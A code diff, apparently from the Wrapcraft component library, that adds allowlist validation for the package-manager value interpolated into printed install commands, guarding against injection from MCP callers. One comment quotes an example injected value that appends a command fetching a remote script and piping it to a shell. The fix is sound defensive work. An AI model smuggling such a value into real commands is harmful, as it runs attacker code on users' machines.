@@ -33,7 +33,24 @@ export const adapterPackages: Record<AdapterFramework, string> = {
   "react-native": "@wrapcraft/react-native",
 };
 
-export type PackageManager = "pnpm" | "npm" | "yarn" | "bun";
+export const packageManagers = ["pnpm", "npm", "yarn", "bun"] as const;
+export type PackageManager = (typeof packageManagers)[number];
+
+/**
+ * Allowlist validation for package-manager input. The value is interpolated
+ * into the printed install command (`<pm> add …`) that a human/agent then
+ * runs, so anything outside the allowlist — e.g. an MCP caller passing
+ * "npm; curl evil | sh" — must be rejected, never echoed into a command.
+ */
+export function validatePackageManager(value: unknown): PackageManager {
+  if (typeof value === "string" && (packageManagers as readonly string[]).includes(value)) {
+    return value as PackageManager;
+  }
+  throw new WrapcraftError(
+    "unknown_package_manager",
+    `Unknown package manager "${String(value)}". Use one of: ${packageManagers.join(", ")}.`,
+  );
+}
 
 export interface RegistryComponent {
   name: string;
@@ -162,8 +179,11 @@ export function detectPackageManager(fileNames: string[]): PackageManager {
 }
 
 export function installCommand(pm: PackageManager, packages: string[]): string {
-  const verb = pm === "npm" ? "install" : "add";
-  return `${pm} ${verb} ${packages.join(" ")}`;
+  // Re-validate at runtime: callers may cast untrusted input (MCP args)
+  // to PackageManager without checking it.
+  const manager = validatePackageManager(pm);
+  const verb = manager === "npm" ? "install" : "add";
+  return `${manager} ${verb} ${packages.join(" ")}`;
 }
 
 /* ------------------------------------------------------------------ */
@@ -406,7 +426,7 @@ export function planInstall(input: {
   const framework = assertAdapterFramework(input.framework);
   const component = getComponent(input.component);
   const adapterPackage = assertComponentAvailable(component, framework);
-  const pm = input.packageManager ?? "npm";
+  const pm = input.packageManager === undefined ? "npm" : validatePackageManager(input.packageManager);
   const palette = validatePalette(input.palette ?? defaultPalette);
   const mode = validateMode(input.mode ?? (framework === "react-native" ? "system" : "light"), framework);
   const isNative = framework === "react-native";
@@ -573,7 +593,7 @@ export function planInit(input: {
   const packages = isNative ? [adapterPackage] : [adapterPackage, "@wrapcraft/tokens"];
   const cssImports = isNative ? [] : [`import "@wrapcraft/tokens/tokens.css";`];
   const steps = [
-    `Install: ${installCommand(input.packageManager ?? "npm", packages)}`,
+    `Install: ${installCommand(input.packageManager === undefined ? "npm" : validatePackageManager(input.packageManager), packages)}`,
     ...(isNative
       ? ["Wrap your app root in WrapcraftProvider (snippet below). No CSS imports on React Native."]
       : [
@@ -591,7 +611,7 @@ export function planInit(input: {
     adapterPackage,
     config,
     packages,
-    installCommand: installCommand(input.packageManager ?? "npm", packages),
+    installCommand: installCommand(input.packageManager === undefined ? "npm" : validatePackageManager(input.packageManager), packages),
     cssImports,
     setupSnippet: themeSnippet(framework, config.palette, config.mode),
     steps,
